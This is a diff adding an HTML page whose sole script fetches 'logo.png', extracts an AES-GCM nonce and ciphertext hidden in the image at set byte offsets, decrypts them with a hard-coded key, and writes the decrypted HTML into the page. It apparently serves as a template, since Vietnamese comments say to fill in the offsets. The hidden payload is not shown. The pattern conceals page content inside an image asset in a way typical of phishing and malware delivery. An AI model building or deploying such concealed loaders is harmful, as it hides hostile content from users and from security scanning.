@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+</head>
+<body>
+<script>
+(async () => {
+  const keyHex = "5a2a1b2cfa59c4a86f32f6a841940ab2";
+  const offsetStart = 316; // Thay bằng số OFFSET ĐẦU
+  const offsetEnd = 328;   // Thay bằng số OFFSET SAU
+
+  const res = await fetch("logo.png");
+  const buf = await res.arrayBuffer();
+
+  const nonce = buf.slice(offsetStart, offsetEnd);
+  const data = buf.slice(offsetEnd);
+
+  const rawKey = new Uint8Array(keyHex.match(/.{1,2}/g).map(b => parseInt(b, 16)));
+  const cryptoKey = await crypto.subtle.importKey("raw", rawKey, "AES-GCM", false, ["decrypt"]);
+  const decrypted = await crypto.subtle.decrypt({ name: "AES-GCM", iv: nonce }, cryptoKey, data);
+
+  const html = new TextDecoder().decode(decrypted);
+  document.open();
+  document.write(html);
+  document.close();
+})();
+</script>
+</body>
+</html>
